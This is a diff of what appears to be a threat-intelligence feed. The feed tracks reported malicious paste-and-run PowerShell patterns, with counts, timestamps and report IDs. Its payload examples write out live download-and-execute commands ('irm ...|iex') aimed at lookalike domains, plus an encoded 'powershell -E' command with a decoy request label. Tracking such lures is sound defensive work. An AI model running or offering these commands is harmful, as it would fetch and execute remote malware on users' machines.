@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 55,
-    "ReportCount": 55,
-    "FirstSeen": "2026-12-10T02:50:55.034000+00:00",
+    "DistinctPayloadCount": 54,
+    "ReportCount": 54,
+    "FirstSeen": "2026-12-10T11:07:37.893000+00:00",
     "LastSeen": "2026-12-16T21:16:25.797000+00:00",
     "ReportIds": [
-      "cmxgymrn304970oml0v37x6ub",
       "cmxhgdjo901b80oml9tcgwh64",
       "cmxhl1k2x01gq0omlcml28v1f",
       "cmxht0wiy01te0omlnqfk3e0c",
@@ -108,7 +107,6 @@
       "irm 'browser.older-codes.beer/fe9beac2b081b3f5'|iex;",
       "irm 'browser.older-codes.beer/ff806684d68193bf'|iex;",
       "irm 'cloflare-codes.beer/351ad3c0234cb0f2'|iex;",
-      "irm 'cloflare-codes.beer/374ccd64802eab8e'|iex;",
       "irm 'cloflare-codes.beer/46ec41911a16200f'|iex;",
       "irm 'cloflare-codes.beer/6871ee4db8c43f75'|iex;",
       "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
@@ -154,12 +152,10 @@
   {
     "Pattern": "IRM <URL> | IEX",
     "DistinctPayloadCount": 7,
-    "ReportCount": 99,
-    "FirstSeen": "2026-12-10T02:50:17.206000+00:00",
+    "ReportCount": 97,
+    "FirstSeen": "2026-12-10T07:19:52.786000+00:00",
     "LastSeen": "2026-12-16T15:08:33.930000+00:00",
     "ReportIds": [
-      "cmxgylygk04720omla3hbw4qf",
-      "cmxgym7ja047q0oml1n3pmgml",
       "cmxh88np605020omluyt2v6h2",
       "cmxh9s1mx00110omlmgux0zzc",
       "cmxha3rj600j30oml3eeq7xo5",
@@ -493,9 +489,9 @@
   {
     "Pattern": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
     "DistinctPayloadCount": 1,
-    "ReportCount": 9,
+    "ReportCount": 10,
     "FirstSeen": "2026-12-14T22:04:11.077000+00:00",
-    "LastSeen": "2026-12-16T18:32:38.911000+00:00",
+    "LastSeen": "2026-12-17T02:34:00.068000+00:00",
     "ReportIds": [
       "cmxntlacc13iy0omlcqxlfkvk",
       "cmxo26n9b15ah0omlmbma8jo7",
@@ -505,7 +501,8 @@
       "cmxo7gvm015tn0omlktoa0zzj",
       "cmxpeh1mg004k0omlglex193p",
       "cmxpsrmgl010w0omli7ev98cp",
-      "cmxqgwyd602js0omltmtdm4sg"
+      "cmxqgwyd602js0omltmtdm4sg",
+      "cmxqy40ca02xx0omluik8ddwt"
     ],
     "PayloadExamples": [
       "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42"
